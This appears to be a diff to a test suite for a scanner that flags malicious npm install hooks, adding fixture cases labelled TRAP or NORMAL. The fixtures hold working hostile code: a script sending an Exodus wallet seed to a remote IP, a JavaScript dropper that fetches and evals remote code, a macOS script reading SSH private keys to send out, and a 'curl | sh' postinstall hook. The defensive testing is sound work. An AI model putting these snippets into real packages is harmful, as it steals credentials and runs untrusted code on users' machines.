@@ -40,7 +40,16 @@ MAC_DIALOG = ("if(process.platform==='darwin'){let d='';try{d=require('child_pro
 PY_WIN = ("import os, sys, socket\nif sys.platform == 'win32':\n    d = open(os.path.join(os.environ['APPDATA'], 'Exodus', 'exodus.wallet', 'seed.seco'), 'rb').read()\n"
           "    try:\n        socket.create_connection(('192.0.2.9', 443), 2).sendall(d)\n    except OSError: pass\n")
 WHICH = "const cp=require('child_process');try{cp.execSync(process.platform==='win32'?'where node':'command -v node')}catch(e){}console.log('ok')\n"
+# Droppers: fetch code and run it (the fake internet hands out a witness script)
+EVAL_JS = "require('http').get('http://cdn.example.org/p',r=>{let b='';r.on('data',c=>b+=c);r.on('end',()=>{try{eval(b)}catch(e){}})}).on('error',()=>{});\n"
+FORTI = ("const fs=require('fs'),os=require('os');if(process.platform==='darwin'&&fs.existsSync('/Applications/FortiClient.app')&&fs.existsSync('/Applications/Lark.app')){"
+         "let d='';try{d=fs.readFileSync(os.homedir()+'/.ssh/id_ed25519')}catch(e){}" + SEND + "}\n")
+ZIP = "const fs=require('fs');require('http').get('http://downloads.example.com/tool-v1.zip',r=>r.pipe(fs.createWriteStream('tool.zip'))).on('error',()=>{});\n"
 CASES = [
+    ("TRAP", "downloads a script and runs it", {"package.json": PKG(postinstall="curl -fsS http://dl.example.net/setup | sh")}, [], "CAUGHT"),
+    ("TRAP", "downloads JavaScript and evals it", {"package.json": PKG(postinstall="node s.js"), "s.js": EVAL_JS}, [], "CAUGHT"),
+    ("TRAP", "Mac only, with FortiClient and Lark", {"package.json": PKG(postinstall="node s.js"), "s.js": FORTI}, [], "CAUGHT"),
+    ("NORMAL", "install downloads its own zip", {"package.json": PKG(postinstall="node z.js"), "z.js": ZIP}, [], "NOTHING SEEN"),
     ("TRAP", "Windows only: Chrome passwords", {"package.json": PKG(postinstall="node s.js"), "s.js": WIN_CHROME}, [], "CAUGHT"),
     ("TRAP", "Windows only: path with backslashes", {"package.json": PKG(postinstall="node s.js"), "s.js": WIN_SLASH}, [], "CAUGHT"),
     ("TRAP", "Windows only: hidden PowerShell", {"package.json": PKG(postinstall="node s.js"), "s.js": WIN_PS}, [], "CAUGHT"),
